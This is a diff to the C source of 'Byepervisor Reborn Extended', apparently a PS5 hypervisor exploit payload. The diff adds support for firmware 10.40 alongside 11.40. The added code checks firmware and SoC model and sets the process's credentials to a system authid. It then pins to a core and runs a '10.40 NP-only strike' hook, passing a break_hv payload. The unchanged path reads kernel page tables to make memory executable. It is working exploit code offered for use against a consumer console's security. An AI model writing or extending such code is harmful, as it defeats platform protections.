@@ -10,6 +10,7 @@
 #include "kdlsym.h"
 #include "khook.h"
 #include "resume_hook_1140.h"
+#include "resume_hook_1040.h"
 #include "util.h"
 #include "paging.h"
 #include "dump.h"
@@ -111,45 +112,72 @@ int main(void)
   printf("[+] Byepervisor Reborn Extended (BYPV_TIER=%d, KEEP_CR3W=%d)\n",
          BYPV_TIER, BYPV_KEEP_CR3W);
 
-  /* 11.40-only guard.  The symbol tables, resume hook offsets, VMCB
-   * scan window and tier bitmasks in this build were derived from a
-   * single firmware.  Running against any other firmware will either
-   * dereference a zero offset or strike a non-matching VMCB layout. */
+  /* Firmware guard.  11.40 uses the full tiered strike; 10.40 (raw
+   * 0x10400007, regular retail) uses the NP-only strike proven by the
+   * 10.40 byepervisor loader and ignores BYPV_TIER. */
   fw = kernel_get_fw_version();
   printf("[+] Detected firmware: %x.%02x\n",
          (fw & 0xFF000000) >> 0x18, (fw & 0x00FF0000) >> 0x10);
 
-  if ((fw & 0xFFFF0000u) != 0x11400000u) {
-    printf("[!] This build supports PS5 firmware 11.40 only. Aborting.\n");
-    notifyf("Byepervisor Reborn Extended\nFirmware %x.%02x not supported (11.40 only).",
-            (fw & 0xFF000000) >> 0x18, (fw & 0x00FF0000) >> 0x10);
-    return -1;
+  {
+    uint32_t fw_hi = fw & 0xFFFF0000u;
+    int is_1040 = (fw_hi == 0x10400000u);
+
+    if (fw_hi != 0x11400000u && !is_1040) {
+      printf("[!] This build supports PS5 firmware 11.40 and 10.40 only. Aborting.\n");
+      notifyf("Byepervisor Reborn Extended\nFirmware %x.%02x not supported (11.40/10.40 only).",
+              (fw & 0xFF000000) >> 0x18, (fw & 0x00FF0000) >> 0x10);
+      return -1;
+    }
+    if (is_1040 && fw != 0x10400007u) {
+      printf("[!] 10.40 support requires retail raw firmware 0x10400007. Aborting.\n");
+      notifyf("Byepervisor Reborn Extended\n10.40 requires raw 0x10400007 (got %08x).", fw);
+      return -1;
+    }
+    if (kdlsym(KERNEL_SYM_HV_MP_STARTUP_CALL) == 0) {
+      printf("[!] %s symbol table missing hv_mp_startup_call. Aborting.\n",
+             is_1040 ? "10.40" : "11.40");
+      notifyf("Byepervisor Reborn Extended\nOffset table corrupt.");
+      return -1;
+    }
+
+    // The hypervisor loader's base physical address changes depending on if its a regular or a pro unit
+    int soc_id = sceKernelGetMainSocId();
+    if (soc_id == 0x840fd0) {
+      g_hv_base_pa = HV_LOADER_PA_PRO;
+      printf("[+] Pro model detected, HV loader PA = 0x%lx\n", g_hv_base_pa);
+      notifyf("Byepervisor Reborn Extended\nDetected pro model (0x%x)\n", soc_id);
+      if (is_1040) {
+        printf("[!] 10.40 Pro is not supported (regular retail only). Aborting.\n");
+        notifyf("Byepervisor Reborn Extended\n10.40 Pro is not supported.");
+        return -1;
+      }
+    } else {
+      g_hv_base_pa = HV_LOADER_PA_REGULAR;
+      printf("[+] Regular model detected, HV loader PA = 0x%lx\n", g_hv_base_pa);
+      notifyf("Byepervisor Reborn Extended\nDetected regular model (0x%x)\n", soc_id);
+    }
+
+    // We need system ucred to pin to core 0
+    kernel_set_ucred_authid(getpid(), 0x4800000000000007);
+
+    cave   = kdlsym(KERNEL_SYM_DATA_CAVE);
+    oracle = cave + KH_OFF_USER;
+
+    pin_to_core(HOOK_CORE);
+
+    if (is_1040) {
+      int r;
+      printf("[+] 10.40 path: NP-only strike (BYPV_TIER not applied; TIER 1-3 are 11.40-only)\n");
+      r = resume_hook_1040_run(cave, g_hv_base_pa, break_hv, break_hv_len);
+      if (r) {
+        printf("[!] 10.40 strike/hook failed: %d\n", r);
+        notifyf("Byepervisor Reborn Extended 10.40\nfailed: %d", r);
+        return r;
+      }
+      return 0;
+    }
   }
-  if (kdlsym(KERNEL_SYM_HV_MP_STARTUP_CALL) == 0) {
-    printf("[!] 11.40 symbol table missing hv_mp_startup_call. Aborting.\n");
-    notifyf("Byepervisor Reborn Extended\nOffset table corrupt.");
-    return -1;
-  }
-
-  // The hypervisor loader's base physical address changes depending on if its a regular or a pro unit
-  int soc_id = sceKernelGetMainSocId();
-  if (soc_id == 0x840fd0) {
-    g_hv_base_pa = HV_LOADER_PA_PRO;
-    printf("[+] Pro model detected, HV loader PA = 0x%lx\n", g_hv_base_pa);
-    notifyf("Byepervisor Reborn Extended\nDetected pro model (0x%x)\n", soc_id);
-  } else {
-    g_hv_base_pa = HV_LOADER_PA_REGULAR;
-    printf("[+] Regular model detected, HV loader PA = 0x%lx\n", g_hv_base_pa);
-    notifyf("Byepervisor Reborn Extended\nDetected regular model (0x%x)\n", soc_id);
-  }
-
-  // We need system ucred to pin to core 0
-  kernel_set_ucred_authid(getpid(), 0x4800000000000007);
-
-  cave   = kdlsym(KERNEL_SYM_DATA_CAVE);
-  oracle = cave + KH_OFF_USER;
-
-  pin_to_core(HOOK_CORE);
 
   // This is so we can send the same payload after resume to experiment with post-HV hax (or not if we want to debug the resume payload)
 #define DEBUG_MP_STARTUP_PAYLOAD 0
@@ -236,7 +264,7 @@ int main(void)
 
 #else // !KHOOK_TEST
 
-  // Make the physical region executable in guest page tables
+  // 11.40 path (unchanged): make the physical region executable in guest page tables
   kernel_pmap   = kdlsym(KERNEL_SYM_PMAP_STORE);
   kernel_pm_cr3 = kread64(kernel_pmap + 0x28);
 
